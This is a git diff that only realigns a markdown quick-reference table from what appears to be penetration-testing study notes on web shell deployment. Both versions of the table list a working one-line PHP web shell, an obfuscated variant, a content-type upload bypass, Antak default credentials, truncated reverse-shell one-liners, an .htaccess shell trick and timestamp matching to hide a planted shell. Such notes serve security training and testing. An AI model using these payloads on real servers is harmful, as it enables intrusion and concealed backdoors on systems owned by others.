@@ -335,19 +335,19 @@ WEB SHELL DEPLOYMENT WORKFLOW
 
 # ⚡ 07 — QUICK REFERENCE
 
-| Goal | Command / Syntax |
-|---|---|
-| **Laudanum Default Path** | `/usr/share/laudanum/{php,aspx,jsp,asp}/` |
-| **Antak Default Path** | `/usr/share/nishang/Antak-WebShell/antak.aspx` |
-| **Bypass Content-Type** | Change `application/x-php` to `image/gif` in Burp |
-| **Minimal PHP Shell** | `<?php if(isset($_REQUEST['cmd'])){ system($_REQUEST['cmd']); } ?>` |
-| **PHP Obfuscation** | `$a='system'; $b=$_GET['cmd']; $a($b);` |
-| **Antak Default Creds** | `Disclaimer` / `ForLegitUseOnly` (Change immediately!) |
-| **PS Reverse Shell** | `powershell -nop -c "$client = New-Object..."` (See Vector 4) |
-| **Python Reverse Shell** | `python -c "import socket,subprocess,os;..."` |
-| **.htaccess Shell** | `AddType application/x-httpd-php .htaccess` + `<?php system... ?>` |
-| **Match Timestamps** | `touch -r /var/www/html/index.php /var/www/html/shell.php` |
-| **Antak vs Laudanum** | Antak = ASPX/PowerShell, Auth, Advanced UI. Laudanum = Multi-platform, basic, no auth. |
+| Goal                      | Command / Syntax                                                                       |
+| ------------------------- | -------------------------------------------------------------------------------------- |
+| **Laudanum Default Path** | `/usr/share/laudanum/{php,aspx,jsp,asp}/`                                              |
+| **Antak Default Path**    | `/usr/share/nishang/Antak-WebShell/antak.aspx`                                         |
+| **Bypass Content-Type**   | Change `application/x-php` to `image/gif` in Burp                                      |
+| **Minimal PHP Shell**     | `<?php if(isset($_REQUEST['cmd'])){ system($_REQUEST['cmd']); } ?>`                    |
+| **PHP Obfuscation**       | `$a='system'; $b=$_GET['cmd']; $a($b);`                                                |
+| **Antak Default Creds**   | `Disclaimer` / `ForLegitUseOnly` (Change immediately!)                                 |
+| **PS Reverse Shell**      | `powershell -nop -c "$client = New-Object..."` (See Vector 4)                          |
+| **Python Reverse Shell**  | `python -c "import socket,subprocess,os;..."`                                          |
+| **.htaccess Shell**       | `AddType application/x-httpd-php .htaccess` + `<?php system... ?>`                     |
+| **Match Timestamps**      | `touch -r /var/www/html/index.php /var/www/html/shell.php`                             |
+| **Antak vs Laudanum**     | Antak = ASPX/PowerShell, Auth, Advanced UI. Laudanum = Multi-platform, basic, no auth. |
 
 ---
 
